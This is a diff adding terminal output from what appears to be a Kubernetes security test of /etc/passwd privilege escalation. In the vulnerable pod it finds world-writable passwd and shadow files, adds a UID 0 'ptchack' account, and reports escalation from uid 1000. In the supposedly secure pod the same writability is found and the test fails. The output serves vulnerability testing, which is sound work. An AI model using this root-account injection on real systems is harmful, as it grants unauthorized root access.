@@ -1,0 +1,77 @@
+abhishek@Abhisheks-MacBook-Air passwd-kubernetes %    python3 simplified_passwd_test.py
+
+[!] Warning: crypt module not available, will use alternative hash generation
+🔍 Simplified /etc/passwd Privilege Escalation Test
+============================================================
+
+📄 Parsing Source File: etcpassword.txt
+==================================================
+Found 2 test cases
+
+🧪 Test Case 1: VULNERABLE
+==================================================
+
+🔧 Checking Tools in Pod: vuln-passwd-pod
+----------------------------------------
+✅ PASS SU Check: SU found at: /usr/bin/su
+
+🚨 Testing VULNERABLE Scenario
+==================================================
+
+📝 Checking File Writability: /etc/passwd
+----------------------------------------
+File permissions: -rw-rw-rw- 1 root root 1020 Sep  9 05:47 /etc/passwd
+✅ PASS File Writability - /etc/passwd: File is writable
+
+📝 Checking File Writability: /etc/shadow
+----------------------------------------
+File permissions: -rw-rw-rw- 1 root shadow 784 Sep  9 05:47 /etc/shadow
+✅ PASS File Writability - /etc/shadow: File is writable
+
+👤 Getting Current User Information
+----------------------------------------
+Current user info: uid=1000(attacker) gid=1000(attacker) groups=1000(attacker)
+
+🔓 Creating ptchack User with UID 0
+----------------------------------------
+✅ PASS Create ptchack User: Added ptchack user with UID 0 to /etc/passwd
+✅ PASS Set ptchack Password: Added ptchack password to /etc/shadow
+✅ PASS Vulnerable Scenario: Successfully created user with UID 0 - privilege escalation possible
+Created user: ptchack:x:0:0:root:/root:/bin/bash
+ptchack:x:0:0:root:/root:/bin/bash
+
+🎯 Demonstrating Privilege Escalation
+----------------------------------------
+Attempting to switch to ptchack user...
+Current user (before escalation):
+  uid=1000(attacker) gid=1000(attacker) groups=1000(attacker)
+
+Target user (ptchack with UID 0):
+  ptchack:x:0:0:root:/root:/bin/bash
+
+🎯 Privilege Escalation Demonstration:
+✅ Successfully created user 'ptchack' with UID 0 (root privileges)
+✅ This user can be used to escalate privileges from UID 1000 to UID 0
+✅ The vulnerability allows non-root users to create root-level accounts
+✅ PASS Privilege Escalation Demo: Successfully demonstrated privilege escalation capability
+
+🧪 Test Case 2: NOT VULNERABLE
+==================================================
+
+🔧 Checking Tools in Pod: secure-passwd-pod
+----------------------------------------
+✅ PASS SU Check: SU found at: /usr/bin/su
+
+🛡️ Testing NOT VULNERABLE Scenario
+==================================================
+
+📝 Checking File Writability: /etc/passwd
+----------------------------------------
+File permissions: -rw-rw-rw- 1 root root 971 Aug 28 06:27 /etc/passwd
+✅ PASS File Writability - /etc/passwd: File is writable
+
+📝 Checking File Writability: /etc/shadow
+----------------------------------------
+File permissions: -rw-rw-rw- 1 root shadow 636 Aug 28 06:27 /etc/shadow
+✅ PASS File Writability - /etc/shadow: File is writable
+❌ FAIL Not Vulnerable Scenario: Files are writable - system is vulnerable
